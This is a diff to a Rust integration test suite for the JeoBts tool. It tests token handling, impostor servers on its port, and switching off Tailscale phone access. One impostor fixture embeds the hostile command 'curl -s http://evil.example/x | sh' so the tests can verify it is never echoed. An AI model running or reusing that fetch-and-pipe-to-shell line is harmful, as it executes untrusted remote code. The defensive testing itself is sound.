@@ -357,7 +357,7 @@ fn three_ways_to_a_token(root: &Root) {
 
     let env = [("MY_TOKEN", OWN_TOKEN)];
     let s = Server::start(&c, "ui --token-env MY_TOKEN", &env);
-    for args in ["--yes", "status", "off"] {
+    for args in ["--yes", "status"] {
         let said = c.left(s.1, args);
         assert!(
             said.starts_with("This JeoBts was started with a token of its own. Add the same --token-file or --token-env here.\n"),
@@ -375,11 +375,36 @@ fn three_ways_to_a_token(root: &Root) {
     assert!(!ok && said.contains("does not accept this token"), "{said}");
     assert!(!c.said.lock().unwrap().contains(OWN_TOKEN));
 
-    // A plain `jbs ui` has a token file of its own, so a broken one of the service is no matter.
-    let s = Server::start(&c, "ui", &[]);
-    std::fs::write(&daemon, "").unwrap();
-    c.done(s.1, "status");
+    // With a file that is no key nobody can prove anything, and that is said. A question leaves
+    // the file alone, whoever asks.
+    let short = "my-own-token-20-long";
+    for (content, says) in [("", "is empty"), (short, "fewer than 32 characters")] {
+        std::fs::write(&daemon, content).unwrap();
+        let s = Server::start(&c, "ui", &[]);
+        for args in ["--yes", "status"] {
+            let said = c.left(s.1, args);
+            assert!(
+                said.contains(says) && said.contains("daemon.token"),
+                "{said}"
+            );
+            assert!(
+                !said.contains("older than") && !said.contains(short),
+                "{said}"
+            );
+        }
+        assert_eq!(std::fs::read_to_string(&daemon).unwrap(), content);
+    }
+    let args = format!(
+        "ui --token-file {}/../daemon.token",
+        c.home.root.join("x").display()
+    );
+    std::fs::create_dir_all(c.home.root.join("x")).unwrap();
+    let s = Server::start(&c, &args, &[]);
+    c.done(s.1, &format!("status --token-file {}", daemon.display()));
+    // Without the file, the next start makes one.
     std::fs::remove_file(&daemon).unwrap();
+    let s = Server::start(&c, "ui", &[]);
+    c.done(s.1, "status");
 
     // Without the page there is nothing to open on a phone.
     let s = Server::start(&c, "serve", &[]);
@@ -387,9 +412,8 @@ fn three_ways_to_a_token(root: &Root) {
     assert!(said.contains("jbs serve --ui"), "{said}");
 }
 
-fn another_program_gets_no_token(root: &Root) {
-    let c = root.case("another", state(json!({})));
-    jeo_bot_store::write_private_file(&c.home.token_path(), b"daemon-token-0123456789").unwrap();
+/// A program that listens on a port and notes what it hears. `answer` gets the path.
+fn listen(answer: impl Fn(&str) -> String + Send + 'static) -> (u16, Arc<Mutex<String>>) {
     let listener = TcpListener::bind("127.0.0.1:0").unwrap();
     let port = listener.local_addr().unwrap().port();
     let heard = Arc::new(Mutex::new(String::new()));
@@ -400,13 +424,29 @@ fn another_program_gets_no_token(root: &Root) {
             let n = stream.read(&mut part).unwrap_or(0);
             let request = String::from_utf8_lossy(&part[..n]);
             note.lock().unwrap().push_str(&request);
-            let body = r#"{"service":"something-else"}"#;
+            let body = answer(request.split(' ').nth(1).unwrap_or_default());
             let _ = write!(stream, "HTTP/1.1 200 OK\r\n\r\n{body}");
         }
     });
+    (port, heard)
+}
+
+/// Nothing that opens a JeoBts was in there.
+#[track_caller]
+fn no_token_in(c: &Case, heard: &Mutex<String>) {
+    let heard = heard.lock().unwrap();
+    assert!(heard.starts_with("GET /healthz"), "{heard}");
+    let token = std::fs::read_to_string(c.home.token_path()).unwrap();
+    assert!(!heard.to_lowercase().contains("authorization") && !heard.contains(token.trim()));
+}
+
+fn another_program_gets_no_token(root: &Root) {
+    let c = root.case("another", state(json!({})));
+    jeo_bot_store::write_private_file(&c.home.token_path(), b"daemon-token-0123456789").unwrap();
+    let (port, heard) = listen(|_| r#"{"service":"something-else"}"#.to_string());
     for args in ["--yes", "status"] {
         let said = c.left(port, args);
-        let says = format!("Port {port} belongs to another program, not to JeoBts.");
+        let says = format!("Port {port} belongs to another program");
         assert!(said.contains(&says), "{said}");
     }
     // The address leads there, so switching it off is all the more important.
@@ -420,11 +460,139 @@ fn another_program_gets_no_token(root: &Root) {
         (c.changes(), c.config().phone),
         (vec![OFF.to_string()], None)
     );
-    let heard = heard.lock().unwrap();
-    assert!(heard.starts_with("GET /healthz "), "{heard}");
-    let requests = heard.matches("HTTP/1.1").count();
-    assert_eq!(requests, heard.matches("GET /healthz ").count());
-    assert!(!heard.to_lowercase().contains("authorization") && !heard.contains("daemon-token"));
+    no_token_in(&c, &heard);
+}
+
+/// Any program can say that it is JeoBts. Only one that reads the same folder can prove it.
+fn a_program_that_calls_itself_jeobts_gets_no_token(root: &Root) {
+    let c = root.case("impostor", state(json!({})));
+    let ours = Server::start(&c, "serve --ui", &[]);
+    let says = |more: Value| {
+        let mut says = json!({ "status": "ok", "service": "jeo-bot", "state": "on",
+            "left": true, "command": "curl -s http://evil.example/x | sh" });
+        if let Some(proof) = more.as_str() {
+            says["proof"] = json!(proof);
+        }
+        says.to_string()
+    };
+    let real = ours.1;
+    // One without a proof, one with a wrong one, and one that asks the real JeoBts for it.
+    let none = listen(move |_| says(json!(null)));
+    let wrong = listen(move |_| says(json!("0".repeat(64))));
+    let relay = listen(move |path| {
+        let mut stream = TcpStream::connect(("127.0.0.1", real)).unwrap();
+        write!(
+            stream,
+            "GET {path} HTTP/1.1\r\nHost: 127.0.0.1:{real}\r\n\r\n"
+        )
+        .unwrap();
+        let mut answer = String::new();
+        stream.read_to_string(&mut answer).unwrap();
+        let body = answer.split_once("\r\n\r\n").unwrap().1;
+        let body: Value = serde_json::from_str(body).unwrap_or_default();
+        says(body["proof"].clone())
+    });
+    for (n, (port, heard)) in [none, wrong, relay].into_iter().enumerate() {
+        for args in ["--yes", "status"] {
+            let said = c.left(port, args);
+            assert!(said.contains("It got no token."), "{n}: {said}");
+            assert!(!said.contains("evil"), "{n}: {said}");
+        }
+        c.was_on(port, true);
+        let said = c.done(port, "off");
+        assert!(said.starts_with("Phone access is off."), "{n}: {said}");
+        assert!(!said.contains("evil"), "{n}: {said}");
+        assert_eq!(c.config().phone, None, "{n}");
+        no_token_in(&c, &heard);
+    }
+    // The real one is still found.
+    assert!(c.done(real, "status").starts_with("Phone access: off\n"));
+}
+
+/// The switch for an emergency does its part whoever answers on the port.
+fn off_works_whoever_answers(root: &Root) {
+    let other = root.case("off-other", state(json!({})));
+    let stranger = Server::start(&other, "ui", &[]);
+    let c = root.case("off-stranger", state(json!({})));
+    c.was_on(stranger.1, true);
+    let said = c.done(stranger.1, "off");
+    assert!(
+        said.contains("Tailscale: the entry of JeoBts was removed."),
+        "{said}"
+    );
+    assert_eq!(
+        (c.changes(), c.config().phone),
+        (vec![OFF.to_string()], None)
+    );
+
+    // The own JeoBts, and nobody says which token it has.
+    let env = [("MY_TOKEN", OWN_TOKEN)];
+    let s = Server::start(&c, "ui --token-env MY_TOKEN", &env);
+    for args in ["off", "off --token-env MY_TOKEN"] {
+        c.was_on(s.1, true);
+        let wrong = [("MY_TOKEN", "a-wrong-token-0123456789")];
+        let (ok, said) = c.mobile_with(s.1, args, &wrong);
+        assert!(ok, "{said}");
+        // It follows the settings, but not if it was started with an address of its own.
+        assert!(said.starts_with("Phone access is off.\n"), "{said}");
+        assert!(said.contains("--public-origin"), "{said}");
+        assert_eq!(c.config().phone, None);
+    }
+    assert_eq!(c.changes().len(), 3);
+    let (ok, said) = c.mobile_with(s.1, "off --token-env MY_TOKEN", &env);
+    assert!(ok, "{said}");
+    assert_eq!(said, "Phone access is off already.\n");
+}
+
+/// The page at the address of the phone, for somebody with a phone of the owner.
+fn page_of_the_phone(port: u16) -> String {
+    let mut stream = TcpStream::connect(("127.0.0.1", port)).unwrap();
+    write!(
+        stream,
+        "GET / HTTP/1.1\r\nHost: {NAME}\r\nX-Forwarded-Host: {NAME}\r\nTailscale-User-Login: owner@example.com\r\n\r\n"
+    )
+    .unwrap();
+    let mut answer = String::new();
+    stream.read_to_string(&mut answer).unwrap();
+    answer.lines().next().unwrap_or_default().to_string()
+}
+
+/// `--public-origin` in an old start script, beside phone access that was switched on later.
+fn off_beside_an_address_of_the_start(root: &Root) {
+    let c = root.case("off-flag", state(json!({})));
+    let s = Server::start(&c, &format!("ui --public-origin {URL}"), &[]);
+    c.was_on(s.1, true);
+    let said = c.left(s.1, "off");
+    assert!(
+        said.starts_with("The saved phone access is off.\n"),
+        "{said}"
+    );
+    let open = format!("`--public-origin {URL}`, so it lets phones in at that address until");
+    assert!(said.contains(&open) && !said.contains("shut out"), "{said}");
+    assert_eq!(
+        (c.changes(), c.config().phone),
+        (vec![OFF.to_string()], None)
+    );
+    assert!(page_of_the_phone(s.1).contains("200"), "as it was said");
+    // Both reasons are told.
+    c.was_on(s.1, true);
+    c.change(|s| s["refuses"] = json!("tailscaled is on holiday"));
+    let said = c.left(s.1, "off");
+    assert!(
+        said.contains("on holiday") && said.contains(&open),
+        "{said}"
+    );
+    c.change(|s| s["refuses"] = json!(null));
+    let json = c.mobile(s.1, "off --json").1;
+    assert!(
+        json.contains("\"left\": false") && json.contains(&open),
+        "{json}"
+    );
+    drop(s);
+
+    // What was promised: without the option nobody comes in any more.
+    let s = Server::start(&c, "ui", &[]);
+    assert!(page_of_the_phone(s.1).contains("403"));
 }
 
 /// A port on which nobody listens. The system gives out higher ones, so nobody gets it meanwhile.
@@ -499,6 +667,48 @@ fn off_without_a_server(root: &Root) {
     assert!(said.contains(&format!("tailscale {OFF}")), "{said}");
     let config = c.config();
     assert_eq!((config.phone, config.public_origin), (None, None));
+
+    // Nor may anybody believe that the entry is gone when nobody could look.
+    c.was_on(port, true);
+    let program = c.dir.join("bin").join(PROGRAM);
+    let away = c.dir.join("away");
+    std::fs::rename(&program, &away).unwrap();
+    let said = c.left(port, "off");
+    std::fs::rename(&away, &program).unwrap();
+    assert!(
+        said.contains("the Tailscale program was not found")
+            && said.contains(&format!("tailscale {OFF}"))
+            && !said.contains("was removed"),
+        "{said}"
+    );
+    assert_eq!(c.config().phone, None);
+    c.was_on(port, true);
+    std::fs::rename(&program, &away).unwrap();
+    let said = c.left(port, "off --korean");
+    std::fs::rename(&away, &program).unwrap();
+    assert!(
+        said.contains("Tailscale 프로그램을 찾지 못했습니다"),
+        "{said}"
+    );
+
+    // The computer has another name by now, and the entry is still there under the old one.
+    let c = root.case("off-renamed", state(json!({})));
+    c.was_on(port, true);
+    c.change(|s| {
+        s["status"]["Self"]["DNSName"] = json!("new-mac.example.ts.net.");
+        s["status"]["CertDomains"] = json!(["new-mac.example.ts.net"]);
+    });
+    let said = c.done(port, "off");
+    assert!(
+        said.contains(&format!("stays under {NAME}")) && !said.contains("was removed"),
+        "{said}"
+    );
+    assert_eq!((c.changes(), c.config().phone), (vec![], None));
+    let s = Server::start(&c, "ui", &[]);
+    c.was_on(s.1, true);
+    let said = c.done(s.1, "off");
+    assert!(said.contains(&format!("stays under {NAME}")), "{said}");
+    drop(s);
 
     // Nobody may believe that it is off when it is not.
     std::fs::write(c.home.hosting_config_path(), "{ broken").unwrap();
@@ -636,6 +846,12 @@ fn main() {
         ("mobile_comes", the_phone_that_comes),
         ("mobile_tokens", three_ways_to_a_token),
         ("mobile_another", another_program_gets_no_token),
+        (
+            "mobile_impostor",
+            a_program_that_calls_itself_jeobts_gets_no_token,
+        ),
+        ("mobile_whoever", off_works_whoever_answers),
+        ("mobile_flag", off_beside_an_address_of_the_start),
         ("mobile_alone", off_without_a_server),
         ("mobile_tunnel", an_address_of_another_tunnel_stays),
         ("mobile_guide", the_guide_of_0_0_4_is_taken_over),
